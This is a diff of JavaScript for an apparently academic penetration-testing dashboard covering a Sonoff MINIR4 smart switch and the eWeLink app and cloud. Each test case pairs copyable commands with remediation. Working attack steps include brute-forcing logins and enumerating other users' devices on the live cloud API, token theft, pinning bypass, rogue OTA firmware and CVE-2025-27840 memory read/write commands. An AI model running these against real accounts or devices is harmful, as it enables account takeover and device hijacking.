+  },
+  {
+    id: 'TC-P-04', layer: 'Protocol', sev: 'High', owasp: 'I7',
+    title: 'TLS Certificate Validation Test',
+    tools: 'SSLScan, OpenSSL',
+    obj: 'Assess the TLS implementation quality: cipher suites, certificate validation, pinning enforcement, and susceptibility to downgrade attacks.',
+    cmds: [
+      { c: '# Full TLS scan', isComment: true },
+      { c: 'sslscan {IP}:8081' },
+      { c: 'sslscan as-mqtts-adapter.coolkit.cc:8883' },
+      { c: '# OpenSSL connection test', isComment: true },
+      { c: 'openssl s_client -connect {IP}:8081 -tls1_2 2>&1 | head -30' },
+      { c: '# Test TLS 1.0 (should be rejected)', isComment: true },
+      { c: 'openssl s_client -connect {IP}:8081 -tls1 2>&1 | grep -E "(Cipher|Protocol|CONNECTED|error)"' },
+      { c: '# Certificate chain inspection', isComment: true },
+      { c: 'openssl s_client -connect as-mqtts-adapter.coolkit.cc:8883 -showcerts 2>/dev/null | openssl x509 -noout -text | head -40' },
+      { c: '# Nmap TLS cipher audit', isComment: true },
+      { c: 'nmap --script ssl-enum-ciphers -p 8081,8883 {IP}' },
+    ],
+    rem: 'Enforce TLS 1.3 minimum. Allow only AEAD cipher suites. Implement certificate pinning in firmware. Reject expired/self-signed certificates.'
+  },
+  {
+    id: 'TC-P-05', layer: 'Protocol', sev: 'High', owasp: 'I3',
+    title: 'HTTP Replay Attack on LAN API',
+    tools: 'Burp Suite, Curl',
+    obj: 'Capture a valid authenticated API request and replay it without modification to test for replay attack protections (nonce, timestamp, HMAC).',
+    cmds: [
+      { c: '# Capture a valid API request with Burp Suite', isComment: true },
+      { c: '# Then replay it directly:', isComment: true },
+      { c: 'curl -X POST http://{IP}:8081/zeroconf/switch -H "Content-Type: application/json" -d \'{"deviceid":"{DEVID}","data":{"switch":"on"}}\'' },
+      { c: '# Replay the same request multiple times', isComment: true },
+      { c: 'for i in $(seq 1 5); do curl -s -o /dev/null -w "%{http_code}\\n" -X POST http://{IP}:8081/zeroconf/switch -H "Content-Type: application/json" -d \'{"deviceid":"{DEVID}","data":{"switch":"on"}}\'; done' },
+      { c: '# Test with modified timestamp (anti-replay check)', isComment: true },
+      { c: 'curl -X POST http://{IP}:8081/zeroconf/switch -H "Content-Type: application/json" -H "X-Timestamp: 1000000" -d \'{"deviceid":"{DEVID}","data":{"switch":"on"}}\'' },
+    ],
+    rem: 'Implement HMAC-SHA256 request signing with timestamp and nonce. Reject requests older than 30 seconds. Require API key authentication on all endpoints.'
+  },
+  {
+    id: 'TC-P-06', layer: 'Protocol', sev: 'Medium', owasp: 'I3',
+    title: 'WebSocket Session Hijacking',
+    tools: 'Burp Suite, wscat',
+    obj: 'Intercept WebSocket connections used by eWeLink app, extract session tokens, and attempt session replay or hijacking across different clients.',
+    cmds: [
+      { c: '# Install wscat for WebSocket testing', isComment: true },
+      { c: 'npm install -g wscat' },
+      { c: '# Connect to device WebSocket (after capturing token from Burp)', isComment: true },
+      { c: 'wscat -c "ws://{IP}:8081/api/ws" -H "Authorization: Bearer {TOKEN}"' },
+      { c: '# Connect to cloud WebSocket endpoint', isComment: true },
+      { c: 'wscat -c "wss://as-alias-01.coolkit.cc:8080/api/ws" -H "Authorization: Bearer {TOKEN}"' },
+      { c: '# Send heartbeat (keep session alive)', isComment: true },
+      { c: 'echo \'{"action":"userOnline","at":"{TOKEN}","apikey":"{DEVID}","appid":"McFJj4Noke1mGDZCR1QarGW7P36YnYbd","sequence":"1","ts":0,"version":8}\' | wscat -c "wss://as-alias-01.coolkit.cc:8080/api/ws"' },
+    ],
+    rem: 'Use WSS (TLS) exclusively. Implement short-lived JWT tokens (15 min max). Validate Origin header. Bind sessions to IP. Rotate tokens on re-authentication.'
+  },
+  {
+    id: 'TC-F-01', layer: 'Firmware', sev: 'High', owasp: 'I9',
+    title: 'UART Serial Access & Boot Log Capture',
+    tools: 'minicom, picocom',
+    obj: 'Establish UART serial console access to the ESP32 chip by physically connecting to test pads, capture boot log, and attempt to access shell or bootloader.',
+    cmds: [
+      { c: '# Identify UART pins: GND, TX, RX on PCB pads', isComment: true },
+      { c: '# Connect USB-UART adapter (3.3V logic)', isComment: true },
+      { c: '# Open serial terminal at ESP32 baud rate', isComment: true },
+      { c: 'sudo minicom -s -D {SERIAL} -b 115200' },
+      { c: '# Alternative with picocom', isComment: true },
+      { c: 'picocom -b 115200 {SERIAL}' },
+      { c: '# Capture boot log to file', isComment: true },
+      { c: 'sudo minicom -D {SERIAL} -b 115200 -C boot_log.txt' },
+      { c: '# Try to interrupt boot loader (press any key during boot)', isComment: true },
+      { c: '# Watch for: esp32> prompt or download mode activation', isComment: true },
+      { c: 'screen {SERIAL} 115200 | tee uart_output.txt' },
+    ],
+    rem: 'Disable UART output in production builds (esp_log_set_level). Apply epoxy to test pads. Enable Flash Encryption to prevent meaningful data extraction.'
+  },
+  {
+    id: 'TC-F-02', layer: 'Firmware', sev: 'Critical', owasp: 'I4',
+    title: 'Firmware Extraction via esptool.py',
+    tools: 'esptool.py',
+    obj: 'Physically extract the complete firmware binary from ESP32 flash memory via UART using esptool.py, enabling offline analysis and reverse engineering.',
+    cmds: [
+      { c: '# Check chip info and connection', isComment: true },
+      { c: 'esptool.py --port {SERIAL} --baud 115200 chip_id' },
+      { c: '# Read full flash (4MB for ESP32-MINI)', isComment: true },
+      { c: 'esptool.py --port {SERIAL} --baud 460800 --chip esp32 read_flash 0x0 0x400000 full_firmware.bin' },
+      { c: '# Read bootloader only', isComment: true },
+      { c: 'esptool.py --port {SERIAL} --baud 115200 read_flash 0x1000 0x6000 bootloader.bin' },
+      { c: '# Read application partition only', isComment: true },
+      { c: 'esptool.py --port {SERIAL} --baud 460800 read_flash 0x10000 0x300000 app.bin' },
+      { c: '# Read partition table', isComment: true },
+      { c: 'esptool.py --port {SERIAL} --baud 115200 read_flash 0x8000 0x1000 partition_table.bin' },
+      { c: '# Verify dump size', isComment: true },
+      { c: 'md5sum full_firmware.bin && ls -lh full_firmware.bin' },
+    ],
+    rem: 'Enable Flash Encryption (AES-128 XTS) in Release mode. Enable Secure Boot V2. Burn JTAG_DISABLE eFuse. These prevent meaningful extraction even with physical access.'
+  },
+  {
+    id: 'TC-F-03', layer: 'Firmware', sev: 'High', owasp: 'I4',
+    title: 'Firmware Filesystem Extraction',
+    tools: 'Binwalk, Firmwalker',
+    obj: 'Analyse the extracted firmware binary to identify and extract embedded filesystems (SPIFFS/LittleFS), configuration files, certificates, and embedded credentials.',
+    cmds: [
+      { c: '# Entropy analysis to locate compressed regions', isComment: true },
+      { c: 'binwalk -E full_firmware.bin' },
+      { c: '# Signature scan and extraction', isComment: true },
+      { c: "binwalk -e --dd='.*' full_firmware.bin" },
+      { c: '# Recursive extraction', isComment: true },
+      { c: 'binwalk --extract --matryoshka full_firmware.bin' },
+      { c: '# Navigate extracted filesystem', isComment: true },
+      { c: 'ls -la _full_firmware.bin.extracted/' },
+      { c: '# Run Firmwalker', isComment: true },
+      { c: 'firmwalker.sh _full_firmware.bin.extracted/ > firmwalker_output.txt' },
+      { c: '# Search for credentials manually', isComment: true },
+      { c: "grep -r 'password\\|passwd\\|secret\\|token\\|key\\|ssid' _full_firmware.bin.extracted/ --include='*.txt' --include='*.cfg' --include='*.json'" },
+      { c: '# Find certificates', isComment: true },
+      { c: "find _full_firmware.bin.extracted/ -name '*.pem' -o -name '*.crt' -o -name '*.key'" },
+    ],
+    rem: 'Encrypt filesystem partition. Remove debug files from production builds. Use certificate stores rather than embedded PEM files. Implement code signing.'
+  },
+  {
+    id: 'TC-F-04', layer: 'Firmware', sev: 'Critical', owasp: 'I1',
+    title: 'Hardcoded Credentials Search',
+    tools: 'Strings, Grep, Firmwalker',
+    obj: 'Search extracted firmware binary and filesystem for hardcoded passwords, API keys, MQTT credentials, and private keys embedded by developers.',
+    cmds: [
+      { c: '# Extract all strings (minimum 8 chars)', isComment: true },
+      { c: 'strings -n 8 full_firmware.bin > all_strings.txt' },
+      { c: '# Search for passwords', isComment: true },
+      { c: "grep -iE '(password|passwd|secret|pwd)\\s*[=:\\\"]+\\s*\\S+' all_strings.txt" },
+      { c: '# Search for API keys and tokens', isComment: true },
+      { c: "grep -iE '(api_key|apikey|token|bearer|auth)\\s*[=:\\\"]+\\s*[A-Za-z0-9]{16,}' all_strings.txt" },
+      { c: '# Search for AWS credentials', isComment: true },
+      { c: "grep -E 'AKIA[0-9A-Z]{16}' all_strings.txt" },
+      { c: '# Search for private keys', isComment: true },
+      { c: "grep -l 'BEGIN.*PRIVATE KEY' _full_firmware.bin.extracted/**/*.* 2>/dev/null" },
+      { c: '# Search for hardcoded IPs and eWeLink endpoints', isComment: true },
+      { c: "grep -oE '([0-9]{1,3}\\.){3}[0-9]{1,3}' all_strings.txt | sort -u" },
+      { c: "grep -oE '[a-zA-Z0-9.-]+\\.(coolkit|ewelink)\\.cc' all_strings.txt" },
+    ],
+    rem: 'Adopt secrets management — provision unique credentials per device during manufacture. Never embed shared secrets in firmware. Use device attestation and PKI.'
+  },
+  {
+    id: 'TC-F-05', layer: 'Firmware', sev: 'Medium', owasp: 'I9',
+    title: 'Reverse Engineering of Binary Logic',
+    tools: 'Ghidra',
+    obj: 'Decompile and reverse engineer ESP32 application firmware to understand authentication logic, cryptographic implementations, and identify logical vulnerabilities.',
+    cmds: [
+      { c: '# Download Xtensa processor module for Ghidra', isComment: true },
+      { c: '# https://github.com/Ebiroll/ghidra-xtensa', isComment: true },
+      { c: '# Launch Ghidra and create new project:', isComment: true },
+      { c: '# Import app.bin → Raw Binary → Xtensa LE 32-bit', isComment: true },
+      { c: '# Run auto-analysis (ESP32: entry point 0x40080000)', isComment: true },
+      { c: '# Key functions to locate:', isComment: true },
+      { c: '# app_main() / auth_validate() / mqtt_command_handler() / nvs_get_str()', isComment: true },
+      { c: '# Run headless analysis:', isComment: true },
+      { c: 'analyzeHeadless /tmp/ghidra_project TestProject -import app.bin -processor Xtensa:LE:32:default -postScript ExportDecompiled.java' },
+      { c: '# Search for strcmp patterns (timing attack vulnerable)', isComment: true },
+      { c: "grep -n 'strcmp\\|strcasecmp' decompiled_output.c 2>/dev/null" },
+    ],
+    rem: 'Use constant-time comparison functions. Sanitise all command inputs. Replace time-seeded RNG with ESP32 hardware RNG (esp_random()). Conduct code audit before release.'
+  },
+  {
+    id: 'TC-F-06', layer: 'Firmware', sev: 'Critical', owasp: 'I4',
+    title: 'OTA Update Mechanism Security Test',
+    tools: 'Wireshark, Burp Suite',
+    obj: 'Assess the OTA update mechanism for: signature verification, transport security (HTTPS vs HTTP), integrity validation, and downgrade attack susceptibility.',
+    cmds: [
+      { c: '# Monitor OTA traffic during update trigger', isComment: true },
+      { c: 'sudo tcpdump -i eth0 host {IP} -w ota_capture.pcap' },
+      { c: '# Intercept with Burp — set as HTTPS proxy, trigger OTA from eWeLink app', isComment: true },
+      { c: '# Create modified firmware (test rogue serve)', isComment: true },
+      { c: 'cp app.bin modified_app.bin && printf "BACKDOOR" >> modified_app.bin' },
+      { c: '# Serve rogue firmware', isComment: true },
+      { c: 'python3 -m http.server 8080' },
+      { c: '# DNS redirect requires MITM from TC-N-04', isComment: true },
+      { c: '# Verify firmware after OTA (check if modified accepted)', isComment: true },
+      { c: 'esptool.py --port {SERIAL} read_flash 0x10000 0x300000 post_ota.bin && md5sum app.bin post_ota.bin' },
+    ],
+    rem: 'Implement RSA-2048 or ECDSA firmware signing. Verify signature before flashing. Use HTTPS exclusively for OTA. Implement anti-rollback eFuse counters.'
+  },
+  {
+    id: 'TC-F-07', layer: 'Firmware', sev: 'High', owasp: 'I4',
+    title: 'Secure Boot & Flash Encryption Check',
+    tools: 'Esptool.py --security-info',
+    obj: 'Query ESP32 eFuse registers to determine whether Secure Boot V2 and Flash Encryption are enabled, identifying security configuration of the chip.',
+    cmds: [
+      { c: '# Read full eFuse summary', isComment: true },
+      { c: 'esptool.py --port {SERIAL} --baud 115200 --chip esp32 efuse_summary' },
+      { c: '# Read security-specific eFuses', isComment: true },
+      { c: 'espefuse.py --port {SERIAL} summary' },
+      { c: '# Check Secure Boot and chip info', isComment: true },
+      { c: 'esptool.py --port {SERIAL} --chip esp32 flash_id' },
+      { c: 'esptool.py --port {SERIAL} get_security_info' },
+      { c: '# Key eFuses: ABS_DONE_0/1 (Secure Boot), JTAG_DISABLE, FLASH_CRYPT_CNT', isComment: true },
+      { c: 'espefuse.py --port {SERIAL} get_custom_mac' },
+    ],
+    rem: 'Enable Flash Encryption (AES-128 XTS) in Release mode. Enable Secure Boot V2 with RSA-3072 key. Burn JTAG_DISABLE eFuse. Set DOWNLOAD_DIS_ENC.'
+  },
+  {
+    id: 'TC-F-08', layer: 'Firmware', sev: 'Critical', owasp: 'I9',
+    title: 'CVE-2025-27840 Bluetooth HCI Command Probe',
+    tools: 'BluetoothUSB, hcitool',
+    obj: 'Test for CVE-2025-27840 — undocumented HCI commands in ESP32 BLE stack that can read/write memory and spoof MAC addresses, bypassing BLE security.',
+    cmds: [
+      { c: '# Install BlueZ', isComment: true },
+      { c: 'sudo apt install bluez bluez-tools -y' },
+      { c: '# Bring up Bluetooth and scan', isComment: true },
+      { c: 'sudo hciconfig hci0 up && sudo hcitool lescan' },
+      { c: 'sudo bluetoothctl scan on' },
+      { c: '# Connect to device BLE', isComment: true },
+      { c: 'sudo hcitool lecc {BTMAC}' },
+      { c: '# Send undocumented ESP32 HCI command (CVE-2025-27840)', isComment: true },
+      { c: '# Opcode 0x3F01 — read memory', isComment: true },
+      { c: 'sudo hcitool cmd 0x3F 0x01 00 00 00 00 04' },
+      { c: '# Opcode 0x3F02 — write memory (test with safe address)', isComment: true },
+      { c: 'sudo hcitool cmd 0x3F 0x02 00 00 00 00 04 00 00 00 00' },
+      { c: '# MAC spoofing command', isComment: true },
+      { c: 'sudo hcitool cmd 0x3F 0x32 AA BB CC DD EE FF' },
+      { c: '# Monitor HCI event responses', isComment: true },
+      { c: 'sudo hcidump -x -V 2>&1 | tee hci_log.txt' },
+    ],
+    rem: 'Apply Espressif patches for CVE-2025-27840 (ESP-IDF >= 5.3.2 / 5.2.4 / 5.1.6). Disable BLE if not required. Apply eFuse restriction to BLE stack.'
+  },
+  {
+    id: 'TC-A-01', layer: 'Web/API', sev: 'Critical', owasp: 'I3',
+    title: 'DIY REST API Authentication Bypass (Port 8081)',
+    tools: 'Burp Suite, Curl',
+    obj: 'Access and control the MINIR4 through DIY/LAN REST API on port 8081 without authentication, testing whether the API enforces access control.',
+    cmds: [
+      { c: '# Get device info — no auth', isComment: true },
+      { c: 'curl -X GET http://{IP}:8081/zeroconf/info' },
+      { c: '# Toggle switch — no auth', isComment: true },
+      { c: 'curl -X POST http://{IP}:8081/zeroconf/switch -H "Content-Type: application/json" -d \'{"deviceid":"{DEVID}","data":{"switch":"on"}}\'' },
+      { c: '# Enumerate all endpoints', isComment: true },
+      { c: 'for ep in info switch signal_strength ota_unlock wifi; do echo "Testing: $ep"; curl -s -o /dev/null -w "%{http_code}" -X POST http://{IP}:8081/zeroconf/$ep; echo; done' },
+      { c: '# Burp Suite: Remove Authorization header in Repeater and replay', isComment: true },
+    ],
+    rem: 'Require API key auth on all DIY API endpoints. Generate unique per-device API keys in encrypted NVS. IP-based allowlisting. Rate limit to 60 req/min per client.'
+  },
+  {
+    id: 'TC-A-02', layer: 'Web/API', sev: 'Critical', owasp: 'I6',
+    title: 'eWeLink API Token Extraction',
+    tools: 'Frida, APKTool, Burp Suite',
+    obj: 'Extract eWeLink cloud API Bearer token, user credentials, and device access tokens from mobile app memory, shared preferences, and intercepted HTTPS traffic.',
+    cmds: [
+      { c: '# Method 1: Burp HTTPS interception (after SSL unpin)', isComment: true },
+      { c: '# Set Android proxy to Burp: Settings > Wi-Fi > Proxy', isComment: true },
+      { c: '# Capture Authorization: Bearer <TOKEN> in Burp HTTP history', isComment: true },
+      { c: '# Method 2: Frida runtime hook', isComment: true },
+      { c: 'frida -U -n com.coolkit.ewelink -l hook_okhttp.js' },
+      { c: '# Method 3: ADB SharedPreferences extraction', isComment: true },
+      { c: 'adb shell run-as com.coolkit.ewelink cat shared_prefs/user_prefs.xml' },
+      { c: 'adb shell run-as com.coolkit.ewelink cat databases/ewelink.db | strings | grep -i token' },
+      { c: '# Method 4: Logcat token leak', isComment: true },
+      { c: "adb logcat -s 'eWeLink' | grep -iE '(token|auth|bearer|key)'" },
+    ],
+    rem: 'Store tokens in Android Keystore. Implement token expiry (24h max). Enforce certificate pinning. Obfuscate token storage with ProGuard/R8 + encryption.'
+  },
+  {
+    id: 'TC-A-03', layer: 'Web/API', sev: 'High', owasp: 'I1',
+    title: 'API Brute-Force / Rate Limiting Test',
+    tools: 'Burp Suite Intruder',
+    obj: 'Test whether the eWeLink cloud API and device LAN API implement rate limiting and account lockout against automated credential brute-force attacks.',
+    cmds: [
+      { c: '# Burp Intruder: capture login POST, set position on password field', isComment: true },
+      { c: '# Load /usr/share/wordlists/rockyou.txt (first 1000), Attack type: Sniper', isComment: true },
+      { c: '# Monitor HTTP 429 (rate limit), 200 (success), 401 (fail)', isComment: true },
+      { c: '# Alternative: curl brute-force loop', isComment: true },
+      { c: 'for pass in $(head -100 /usr/share/wordlists/rockyou.txt); do code=$(curl -s -o /dev/null -w "%{http_code}" -X POST https://cn-apia.coolkit.cn/v2/user/login -H "Content-Type: application/json" -d "{\"email\":\"{EMAIL}\",\"password\":\"$pass\"}"); echo "$pass: $code"; sleep 0.1; done' },
+      { c: '# LAN API rate limit test with ApacheBench', isComment: true },
+      { c: 'ab -n 1000 -c 50 -p payload.json -T application/json http://{IP}:8081/zeroconf/switch' },
+    ],
+    rem: 'Exponential backoff lockout: 5 fails → 30s, 10 → 5min, 15 → account lock + email alert. CAPTCHA on web login. IP-based rate limiting. Mandatory 2FA.'
+  },
+  {
+    id: 'TC-A-04', layer: 'Web/API', sev: 'High', owasp: 'I6',
+    title: 'Insecure Data Storage in eWeLink App',
+    tools: 'APKTool, ADB shell',
+    obj: 'Examine eWeLink Android application local storage for credentials, tokens, device lists, and PII stored insecurely in SharedPreferences, SQLite, or external storage.',
+    cmds: [
+      { c: '# List app data directory', isComment: true },
+      { c: 'adb shell run-as com.coolkit.ewelink ls -la /data/data/com.coolkit.ewelink/' },
+      { c: '# Extract SharedPreferences', isComment: true },
+      { c: 'adb shell run-as com.coolkit.ewelink cat shared_prefs/user_prefs.xml > user_prefs.xml' },
+      { c: 'adb pull /data/data/com.coolkit.ewelink/shared_prefs/ ./ewelink_prefs/' },
+      { c: '# Extract SQLite databases', isComment: true },
+      { c: 'adb pull /data/data/com.coolkit.ewelink/databases/ ./ewelink_db/' },
+      { c: "sqlite3 ewelink_db/ewelink.db .dump | grep -iE '(token|pass|email|device)'" },
+      { c: '# Check external storage', isComment: true },
+      { c: 'adb shell ls /sdcard/Android/data/com.coolkit.ewelink/' },
+      { c: "adb shell run-as com.coolkit.ewelink grep -r 'token\\|password\\|email' /data/data/com.coolkit.ewelink/" },
+    ],
+    rem: 'Encrypt all sensitive SharedPreferences using Android Keystore + EncryptedSharedPreferences. Use Room/SQLCipher. Clear tokens from logs. No tokens in INFO/DEBUG level.'
+  },
+  {
+    id: 'TC-A-05', layer: 'Web/API', sev: 'Medium', owasp: 'I9',
+    title: 'eWeLink APK Static Analysis',
+    tools: 'APKTool, JADX',
+    obj: 'Decompile eWeLink Android APK to recover Java source and analyse for hardcoded secrets, insecure patterns, debug flags, and security misconfigurations.',
+    cmds: [
+      { c: '# Pull APK from device', isComment: true },
+      { c: 'adb shell pm path com.coolkit.ewelink' },
+      { c: 'adb pull /data/app/com.coolkit.ewelink-1.apk ./ewelink.apk' },
+      { c: '# Decompile with APKTool (resources + manifest)', isComment: true },
+      { c: 'apktool d ewelink.apk -o ewelink_decompiled/' },
+      { c: "grep -E '(exported|permission|debuggable)' ewelink_decompiled/AndroidManifest.xml" },
+      { c: '# Decompile Java with JADX', isComment: true },
+      { c: 'jadx -d ewelink_source/ ewelink.apk' },
+      { c: '# Search for hardcoded secrets', isComment: true },
+      { c: "grep -r 'api_key\\|secret\\|password\\|private' ewelink_source/sources/ --include='*.java'" },
+      { c: '# Check cleartext traffic permission', isComment: true },
+      { c: "grep 'usesCleartextTraffic' ewelink_decompiled/AndroidManifest.xml" },
+      { c: 'cat ewelink_decompiled/res/xml/network_security_config.xml 2>/dev/null' },
+    ],
+    rem: 'Apply ProGuard/R8 obfuscation. Remove hardcoded secrets. Disable debug logging in release. Set android:debuggable=false. Enable android:usesCleartextTraffic=false.'
+  },
+  {
+    id: 'TC-A-06', layer: 'Web/API', sev: 'High', owasp: 'I3',
+    title: 'Cloud API IDOR (Insecure Direct Object Reference)',
+    tools: 'Burp Suite',
+    obj: 'Test whether the eWeLink cloud API enforces proper authorisation, or whether an authenticated user can access/control another user\'s devices by manipulating device IDs.',
+    cmds: [
+      { c: '# Baseline: get own device list', isComment: true },
+      { c: "curl -H 'Authorization: Bearer {TOKEN}' https://cn-apia.coolkit.cn/v2/device/thing" },
+      { c: '# Extract device IDs from response', isComment: true },
+      { c: "curl -s -H 'Authorization: Bearer {TOKEN}' https://cn-apia.coolkit.cn/v2/device/thing | python3 -m json.tool | grep deviceid" },
+      { c: '# Test IDOR: substitute sequential/enumerated device IDs', isComment: true },
+      { c: "curl -H 'Authorization: Bearer {TOKEN}' 'https://cn-apia.coolkit.cn/v2/device/thing?deviceid=INCREMENTED_ID'" },
+      { c: '# Test control of enumerated device', isComment: true },
+      { c: 'curl -X POST -H "Authorization: Bearer {TOKEN}" -H "Content-Type: application/json" https://cn-apia.coolkit.cn/v2/device/thing -d \'{"thingList":[{"itemType":1,"id":"OTHER_DEVICE_ID"}]}\'' },
+      { c: '# Test across endpoints', isComment: true },
+      { c: "for ep in thing/status thing/batch; do curl -H 'Authorization: Bearer {TOKEN}' \"https://cn-apia.coolkit.cn/v2/device/$ep?deviceid={DEVID}\"; done" },
+    ],
+    rem: 'Implement server-side ownership validation on every API call. Use UUIDs instead of sequential IDs. Add audit logging for all cross-device API requests.'
+  },
+  {
+    id: 'TC-A-07', layer: 'Web/API', sev: 'Medium', owasp: 'I7',
+    title: 'SSL/TLS Pinning Check on eWeLink App',
+    tools: 'Frida, Objection',
+    obj: 'Determine whether eWeLink implements SSL/TLS certificate pinning, and bypass it using Frida/Objection to enable full HTTPS traffic interception.',
+    cmds: [
+      { c: '# Step 1: Test direct Burp interception — if SSL error, pinning is active', isComment: true },
+      { c: '# Step 2: Push Frida server to device', isComment: true },
+      { c: 'adb push frida-server /data/local/tmp/' },
+      { c: 'adb shell chmod 755 /data/local/tmp/frida-server' },
+      { c: 'adb shell /data/local/tmp/frida-server &' },
+      { c: '# Step 3: Automated bypass with Objection', isComment: true },
+      { c: 'objection -g com.coolkit.ewelink explore' },
+      { c: '# In Objection shell: android sslpinning disable', isComment: true },
+      { c: '# Step 4: Manual Frida hook if Objection fails', isComment: true },
+      { c: 'frida -U -n com.coolkit.ewelink -l ssl_unpin.js' },
+      { c: '# Step 5: Verify bypass — check Burp for HTTPS traffic', isComment: true },
+      { c: "apktool d ewelink.apk && grep -r 'CertificatePinner\\|checkServerTrusted' ewelink_source/ 2>/dev/null" },
+    ],
+    rem: 'Multi-layer pinning: OkHttp CertificatePinner + custom TrustManager with certificate hash validation. Use backup pins for certificate rotation. Update pins each major release.'
+  },
+];
+
+// ── STATE ──────────────────────────────────────────────────────────────────────
+let activeTab = 'all';
+let activeSev = 'all';
+let activeOwasp = 'all';
+
+function getCfg() {
+  return {
+    ip: document.getElementById('cfg_ip').value || '<MINIR4_IP>',
+    gw: document.getElementById('cfg_gw').value || '<GATEWAY_IP>',
+    devid: document.getElementById('cfg_devid').value || '<DEVICE_ID>',
+    mqtt: document.getElementById('cfg_mqtt').value || '<MQTT_BROKER>',
+    btmac: document.getElementById('cfg_btmac').value || '<DEVICE_BT_MAC>',
+    serial: document.getElementById('cfg_serial').value || '/dev/ttyUSB0',
+    wlan: document.getElementById('cfg_wlan').value || 'wlan0',
+    bssid: document.getElementById('cfg_bssid').value || '<BSSID>',
+    token: document.getElementById('cfg_token').value || '<API_TOKEN>',
+    email: document.getElementById('cfg_email').value || '<TARGET_EMAIL>',
+  };
+}
+
+function fillCmd(cmd, cfg) {
+  return cmd
+    .replace(/{IP}/g, cfg.ip)
+    .replace(/{GW}/g, cfg.gw)
+    .replace(/{DEVID}/g, cfg.devid)
+    .replace(/{MQTT}/g, cfg.mqtt)
+    .replace(/{BTMAC}/g, cfg.btmac)
+    .replace(/{SERIAL}/g, cfg.serial)
+    .replace(/{WLAN}/g, cfg.wlan)
+    .replace(/{BSSID}/g, cfg.bssid)
+    .replace(/{TOKEN}/g, cfg.token)
+    .replace(/{EMAIL}/g, cfg.email);
+}
+
+// ── RENDER ─────────────────────────────────────────────────────────────────────
+function renderCards() {
+  const cfg = getCfg();
+  const container = document.getElementById('cardsContainer');
+  container.innerHTML = '';
+  let vis = 0;
+
+  TC.forEach(tc => {
+    const tabMatch = activeTab === 'all' || tc.layer === activeTab;
+    const sevMatch = activeSev === 'all' || tc.sev === activeSev;
+    const owaspMatch = activeOwasp === 'all' || tc.owasp === activeOwasp;
+    if (!tabMatch || !sevMatch || !owaspMatch) return;
+    vis++;
+
+    const card = document.createElement('div');
+    card.className = 'tc-card';
+    card.dataset.sev = tc.sev;
+    card.dataset.layer = tc.layer;
+
+    // Build commands HTML
+    let cmdsHtml = '';
+    let allCmds = [];
+    tc.cmds.forEach(cmd => {
+      const filled = fillCmd(cmd.c, cfg);
+      if (cmd.isComment) {
+        cmdsHtml += `<span class="cmd-comment">${escHtml(filled)}</span>`;
+      } else {
+        allCmds.push(filled);
+        cmdsHtml += `
+          <div class="cmd-line">
+            <span class="cmd-text">${escHtml(filled)}</span>
+            <button class="cmd-copy" onclick="copyCmd(this,'${escAttr(filled)}')">COPY</button>
+          </div>`;
+      }
+    });
+
+    card.innerHTML = `
+      <div class="tc-header" onclick="toggleCard(this)">
+        <span class="tc-id">${tc.id}</span>
+        <span class="tc-title">${tc.title}</span>
+        <span class="tools-tag">[${tc.tools}]</span>
+        <span class="owasp-tag">${tc.owasp}</span>
+        <span class="sev-badge sev-${tc.sev}">${tc.sev}</span>
+        <span class="expand-arrow">▼</span>
+      </div>
+      <div class="tc-body">
+        <div class="tc-section">
+          <div class="tc-section-label">Objective</div>
+          <p>${tc.obj}</p>
+        </div>
+        <div class="commands-block">
+          <div class="commands-header">
+            <span class="commands-label">Commands / Procedure</span>
+            <button class="copy-all-btn" onclick="copyAll(this, ${JSON.stringify(allCmds)})">COPY ALL COMMANDS</button>
+          </div>
+          ${cmdsHtml}
+        </div>
+        <div class="tc-section">
+          <div class="tc-section-label">Remediation</div>
+          <div class="remediation-text">${tc.rem}</div>
+        </div>
+      </div>`;
+
+    container.appendChild(card);
+  });
+
+  document.getElementById('stat_vis').textContent = vis;
+}
+
+function escHtml(s) {
+  return s.replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;').replace(/"/g,'&quot;');
+}
+
+function escAttr(s) {
+  return s.replace(/\\/g,'\\\\').replace(/'/g,"\\'").replace(/\n/g,'\\n');
+}
+
+function toggleCard(header) {
+  header.parentElement.classList.toggle('open');
+}
+
+function rebuildCommands() {
+  const cfg = getCfg();
+  document.querySelectorAll('.cmd-text').forEach(el => {
+    const raw = el.getAttribute('data-raw');
+    if (raw) el.textContent = fillCmd(raw, cfg);
+  });
+  // Re-render to update dynamic content
+  renderCards();
+}
+
+// ── FILTERS ────────────────────────────────────────────────────────────────────
+function toggleFilter(type, val, btn) {
+  if (type === 'sev') {
+    activeSev = val;
+    document.querySelectorAll('.filter-bar .filter-btn').forEach(b => {
+      if (['ALL','CRITICAL','HIGH','MEDIUM','LOW'].includes(b.textContent)) b.classList.remove('active');
+    });
+  } else {
+    activeOwasp = val;
+    document.querySelectorAll('.filter-bar .filter-btn').forEach(b => {
+      if (!['ALL','CRITICAL','HIGH','MEDIUM','LOW'].includes(b.textContent)) b.classList.remove('active');
+    });
+  }
+  btn.classList.add('active');
+  renderCards();
+}
+
+function switchTab(tab, btn) {
+  activeTab = tab;
+  document.querySelectorAll('.tab').forEach(t => t.classList.remove('active'));
+  btn.classList.add('active');
+  renderCards();
+}
+
+// ── COPY ───────────────────────────────────────────────────────────────────────
+function copyCmd(btn, cmd) {
+  navigator.clipboard.writeText(cmd).then(() => {
+    btn.textContent = 'OK';
+    btn.classList.add('copied');
+    setTimeout(() => { btn.textContent = 'COPY'; btn.classList.remove('copied'); }, 1500);
+  });
+}
+
+function copyAll(btn, cmds) {
+  const text = cmds.join('\n');
+  navigator.clipboard.writeText(text).then(() => {
+    btn.textContent = 'COPIED!';
+    btn.classList.add('copied');
+    setTimeout(() => { btn.textContent = 'COPY ALL COMMANDS'; btn.classList.remove('copied'); }, 2000);
+    showToast('Commands copied to clipboard');
+  });
+}
+
+function showToast(msg) {
+  const t = document.getElementById('toast');
+  t.textContent = msg;
+  t.classList.add('show');
+  setTimeout(() => t.classList.remove('show'), 2500);
+}
+
+// ── GENERATE BASH SCRIPT ───────────────────────────────────────────────────────
+function generateScript() {
+  const cfg = getCfg();
+  const ts = new Date().toISOString().slice(0,10);
+  let script = `#!/usr/bin/env bash
+# ═══════════════════════════════════════════════════════════════════════════════
+# VAPT Script — Sonoff MINIR4 Smart Switch (ESP32)
+# Generated: ${ts} | LJ University MSc Cyber Security
+# WARNING: For authorised testing on owned/consented devices in isolated lab only
+# ═══════════════════════════════════════════════════════════════════════════════
+
+set -euo pipefail
+
+# ── TARGET CONFIGURATION ──────────────────────────────────────────────────────
+MINIR4_IP="${cfg.ip}"
+GATEWAY_IP="${cfg.gw}"
+DEVICE_ID="${cfg.devid}"
